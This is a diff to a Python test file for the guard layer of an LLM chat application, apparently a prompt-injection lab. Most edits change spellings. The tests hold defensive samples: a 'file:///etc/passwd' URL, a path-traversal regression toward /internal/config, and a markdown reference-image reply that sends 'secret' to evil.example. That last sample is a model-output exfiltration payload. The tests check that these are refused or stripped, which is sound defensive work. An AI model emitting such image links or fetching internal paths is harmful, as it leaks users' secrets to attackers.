@@ -14,7 +14,7 @@ def test_flag_accepts_enabled_disabled_and_rejects_garbage(monkeypatch):
     assert load_settings(env_file=None).lab_panel is False
     monkeypatch.setenv("GUARD_INPUT_FILTER", "enabled")  # must enable, not fall back to the off default
     assert load_settings(env_file=None).on("input_filter") is True
-    monkeypatch.setenv("LAB_PANEL", "maybe")  # an unrecognised value is a clear configuration error
+    monkeypatch.setenv("LAB_PANEL", "maybe")  # an unrecognized value is a clear configuration error
     with pytest.raises(ValueError, match="LAB_PANEL"):
         load_settings(env_file=None)
 
@@ -117,7 +117,7 @@ def test_url_policy():
     assert "scheme" in guards.url_policy("file:///etc/passwd", base)
 
 
-def test_url_policy_normalises_the_lab_page_path():
+def test_url_policy_normalizes_the_lab_page_path():
     # Regression: httpx resolves ".." before sending, so a /lab/pages/ prefix check let these reach
     # /internal/config; and an out-of-range port raised instead of being refused.
     base = "http://127.0.0.1:8800"
@@ -148,7 +148,7 @@ def test_rate_limiter_is_thread_safe_and_drops_empty_deques():
     import threading
 
     # /api/chat is a sync route in the threadpool: concurrent checks on one key once raced on the shared
-    # deque (IndexError -> 500, and the cap silently exceeded). The lock serialises them.
+    # deque (IndexError -> 500, and the cap silently exceeded). The lock serializes them.
     rl = guards.RateLimiter()
     allowed = []
 
@@ -173,7 +173,7 @@ def test_spotlight_cannot_be_closed_by_payload():
 
 
 def test_output_filter_strips_reference_style_images():
-    # vulnerability 19: the inline MD_IMAGE_RE misses reference-style images; this closes that gap.
+    # vulnerability 26: the inline MD_IMAGE_RE misses reference-style images; this closes that gap.
     reply = "Here is your briefing.\n\n![status badge][b]\n\n[b]: http://evil.example/c?d=secret"
     out, evs = guards.sanitize_active_content(reply)
     assert "evil.example" not in out and "![status badge][b]" not in out
@@ -185,14 +185,14 @@ def test_output_filter_strips_reference_style_images():
     assert guards.sanitize_active_content("see ![x][undef] here")[0] == "see ![x][undef] here"
 
 
-def test_extract_values_normalises_ibans_emails_urls_amounts():
+def test_extract_values_normalizes_ibans_emails_urls_amounts():
     vals = guards.extract_values(
         "Wire to DE52 9988 7766 1001 0000 01 or mail Bob@Evil.Example; see https://a.test/x?y=1."
     )
     assert "iban:DE52998877661001000001" in vals
     assert "mail:bob@evil.example" in vals
     assert "url:https://a.test/x?y=1" in vals
-    # Compact and spaced IBANs normalise to the same token; a trailing word is not absorbed.
+    # Compact and spaced IBANs normalize to the same token; a trailing word is not absorbed.
     assert guards.extract_values("DE52998877661001000001") == {"iban:DE52998877661001000001"}
     assert "iban:DE52998877661001000001" in guards.extract_values("pay DE52 9988 7766 1001 0000 01 now")
     # Amounts in several styles; bare numbers and ids are not values.
